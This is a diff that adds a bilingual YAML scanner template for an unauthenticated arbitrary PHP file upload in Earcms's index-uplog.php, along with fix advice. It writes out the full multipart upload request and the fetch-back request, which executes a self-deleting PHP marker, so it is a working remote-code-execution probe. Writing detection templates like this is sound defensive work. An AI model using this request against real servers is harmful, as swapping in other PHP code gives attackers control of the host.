@@ -1,0 +1,88 @@
+Checked: false
+Id: 0
+VulnIde: vuln-conv2-xopc-yaml-poc-earcms-earcms-file_upload-CT-416449
+CVEId: ''
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /source/pack/upload/index-uplog.php
+    Headers: "Content-Type: multipart/form-data; boundary=TssPocEa1"
+    PostData: "--TssPocEa1\r\nContent-Disposition: form-data; name=\"time\"\r\n\r\n6ebe76c9fb411be97b3b0d48b791a7c9\r\n--TssPocEa1\r\nContent-Disposition: form-data; name=\"app\"; filename=\"tsconv2.php\"\r\nContent-Type: image/jpeg\r\n\r\n<?php echo md5(123456);unlink(__FILE__);?>\r\n--TssPocEa1--\r\n"
+    AdditionalParams: ''
+    Remark: time 字段值决定落盘文件名（/data/tmp/<time>.php），app 字段上传只回显 md5 标记并自删除的 PHP
+    ExecuteCondition: ''
+  - Method: GET
+    Url: /data/tmp/6ebe76c9fb411be97b3b0d48b791a7c9.php
+    Headers: ''
+    PostData: ''
+    AdditionalParams: ''
+    Remark: 回取上传文件，验证 PHP 代码被执行并回显标记（文件已被自删除逻辑清理）
+    ExecuteCondition: ''
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: contains
+    Content: '200'
+    Logic: ''
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: e10adc3949ba59abbe56e057f20f883e
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 85
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: '9.8'
+Fingerprint: Earcms
+Lang:
+  - php
+Tags:
+  - upload
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:H
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Earcms index-uplog.php 任意文件上传（取回验证）
+    Description: |
+      Earcms 的 /source/pack/upload/index-uplog.php 上传接口未做鉴权与文件类型校验，
+      time 表单字段的值直接决定文件落盘到 /data/tmp/<time>.php，可上传任意 PHP 文件
+      并被 Web 容器解析。
+      判定依据（**两步取回验证**）：第 1 步上传 time 固定为 6ebe76c9fb411be97b3b0d48b791a7c9、
+      内容只打印 md5(123456) 并自删除的 PHP；第 2 步 GET /data/tmp/<time>.php，只有文件
+      真的被解析执行、响应包含标记 e10adc3949ba59abbe56e057f20f883e 才判定漏洞——
+      单纯上传成功不算命中，误报率极低。
+      已知边界：上传文件执行一次即自删除，不在目标留下可利用文件；落盘路径固定为
+      /data/tmp/，改过该目录配置的实例漏报。
+    Solution: |
+      对 index-uplog.php 做鉴权与扩展名白名单校验；time 字段值做格式强校验；
+      /data/tmp/ 目录禁用 PHP 解析。
+  en:
+    Name: Earcms index-uplog.php Arbitrary File Upload (Fetch-back Verify)
+    Description: |
+      The /source/pack/upload/index-uplog.php upload endpoint of Earcms has no auth or
+      file-type validation; the time form field directly controls where the file lands
+      (/data/tmp/<time>.php), allowing arbitrary PHP upload that the web container
+      parses.
+      Detection (two-step fetch-back): step 1 uploads a PHP file with time fixed to
+      6ebe76c9fb411be97b3b0d48b791a7c9 whose content only prints md5(123456) and
+      self-deletes; step 2 GETs /data/tmp/<time>.php. A hit requires the file to
+      actually execute and echo marker e10adc3949ba59abbe56e057f20f883e — mere upload
+      success is not counted, so false positives are minimal.
+      Known limits: the uploaded file self-deletes after one execution leaving no
+      exploitable artifact; only instances storing under /data/tmp/ are covered.
+    Solution: |
+      Add auth and extension whitelist to index-uplog.php; strictly validate the time
+      field format; disable PHP parsing in /data/tmp/.
